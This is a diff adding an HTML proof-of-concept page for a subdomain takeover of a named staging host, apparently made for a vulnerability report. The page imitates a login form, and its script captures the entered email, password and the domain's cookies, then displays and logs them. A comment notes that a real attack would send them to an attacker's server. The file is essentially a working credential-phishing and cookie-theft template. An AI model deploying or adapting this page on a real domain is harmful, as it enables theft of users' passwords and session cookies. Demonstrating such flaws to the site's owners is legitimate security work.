@@ -1,0 +1,96 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Stripchat - Staging Environment</title>
+    <style>
+        body { 
+            font-family: Arial, sans-serif; 
+            background: #1a1a1a; 
+            color: white; 
+            text-align: center; 
+            padding: 50px; 
+        }
+        .container { 
+            max-width: 400px; 
+            margin: 0 auto; 
+            background: #2a2a2a; 
+            padding: 30px; 
+            border-radius: 10px; 
+        }
+        .logo { 
+            font-size: 24px; 
+            color: #ff6b6b; 
+            margin-bottom: 20px; 
+        }
+        input { 
+            width: 100%; 
+            padding: 10px; 
+            margin: 10px 0; 
+            border: none; 
+            border-radius: 5px; 
+        }
+        button { 
+            width: 100%; 
+            padding: 12px; 
+            background: #ff6b6b; 
+            color: white; 
+            border: none; 
+            border-radius: 5px; 
+            cursor: pointer; 
+        }
+        .warning { 
+            background: #ff4444; 
+            padding: 15px; 
+            margin: 20px 0; 
+            border-radius: 5px; 
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">🔥 STRIPCHAT STAGING</div>
+        <div class="warning">
+            <h3>⚠️ SUBDOMAIN TAKEOVER POC</h3>
+            <p>This demonstrates the vulnerability in staging.stripchat.com</p>
+        </div>
+        <h2>Login Required</h2>
+        <form id="loginForm">
+            <input type="email" placeholder="Email" id="email" required>
+            <input type="password" placeholder="Password" id="password" required>
+            <button type="submit">Login to Staging</button>
+        </form>
+        <div id="result"></div>
+    </div>
+    
+    <script>
+        // Cookie theft demonstration
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            // Collect form data
+            const email = document.getElementById('email').value;
+            const password = document.getElementById('password').value;
+            
+            // Show stolen data
+            document.getElementById('result').innerHTML = 
+                '<div style="background: #444; padding: 15px; margin-top: 20px; border-radius: 5px;">' +
+                '<h3>🚨 CREDENTIALS STOLEN:</h3>' +
+                '<p>Email: ' + email + '</p>' +
+                '<p>Password: ' + password + '</p>' +
+                '<p>Cookies: ' + document.cookie + '</p>' +
+                '<p>Domain: staging.stripchat.com</p>' +
+                '</div>';
+            
+            // In real attack, this would be sent to attacker's server
+            console.log('Stolen credentials:', {email, password, cookies: document.cookie});
+        });
+        
+        // Display current cookies
+        if (document.cookie) {
+            console.log('Available cookies:', document.cookie);
+        }
+    </script>
+</body>
+</html>
